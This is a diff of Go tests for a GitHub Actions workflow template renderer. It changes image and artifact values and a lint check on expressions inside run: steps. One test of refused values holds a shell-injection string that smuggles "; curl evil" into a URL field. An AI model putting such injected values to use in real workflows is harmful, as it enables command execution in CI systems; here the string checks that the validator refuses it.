@@ -20,10 +20,10 @@ var workflowNames = []string{"factory.yml", "factory-events.yml"}
 // workflowValues are the values the tests render with, plus `changes`.
 func workflowValues(changes ...any) *strictjson.Object {
 	digest := "sha256:" + strings.Repeat("a", 64)
-	o := obj("core_url", "https://github.com/example-org/factory/releases/download/v0.1.0/factory.pyz",
+	o := obj("core_url", "https://github.com/example-org/factory/releases/download/v0.1.0/factory-linux-amd64",
 		"core_sha256", strings.Repeat("b", 64),
 		"harness_image", "ghcr.io/example-org/factory-harness:1@"+digest,
-		"proxy_image", "python:3.12-slim@"+digest,
+		"proxy_image", "alpine:3.22@"+digest,
 		"test_image", "ghcr.io/example-org/app-test@"+digest,
 		"default_branch", "main", "label_prefix", "factory:", "step_minutes", "20")
 	for i := 0; i < len(changes); i += 2 {
@@ -94,8 +94,8 @@ func TestWorkflowTemplatesRenderAndPassTheLint(t *testing.T) {
 func TestWorkflowBadValuesAreRefused(t *testing.T) {
 	b64 := strings.Repeat("b", 64)
 	for _, x := range []struct{ name, key, value, shown string }{
-		{"factory.yml", "core_url", "https://x.example/f.pyz' ; curl evil '",
-			`"https://x.example/f.pyz' ; curl evil '"`},
+		{"factory.yml", "core_url", "https://x.example/f' ; curl evil '",
+			`"https://x.example/f' ; curl evil '"`},
 		{"factory.yml", "core_url", "http://x/f", "'http://x/f'"},
 		{"factory.yml", "core_sha256", strings.ToUpper(b64), "'" + strings.ToUpper(b64) + "'"},
 		{"factory.yml", "core_sha256", b64 + "\n", "'" + b64 + `\n'`},
@@ -138,9 +138,10 @@ func TestWorkflowLintAnUnpinnedAction(t *testing.T) {
 
 func TestWorkflowLintAnExpressionInRun(t *testing.T) {
 	good := render(t, "factory.yml")
-	const step = `run: python3 -I "$RUNNER_TEMP/factory.pyz" publish --failure`
-	equal(t, changed(t, good, step, "run: echo ${{ inputs.key }}"),
-		arr("line "+itoa(lineOf(t, good, step))+": expression inside run: (pass it through env:)"))
+	// The finding names the `run: |` line, above the script.
+	const step = `"$RUNNER_TEMP/factory-core" publish --failure`
+	equal(t, changed(t, good, step, "echo ${{ inputs.key }}"),
+		arr("line "+itoa(lineOf(t, good, step)-1)+": expression inside run: (pass it through env:)"))
 	for _, header := range []string{"|", ">-", "|+2"} {
 		text := "permissions: {}\njobs:\n  x:\n    steps:\n      - run: " + header +
 			"\n\n          echo ${{ a }}\n"
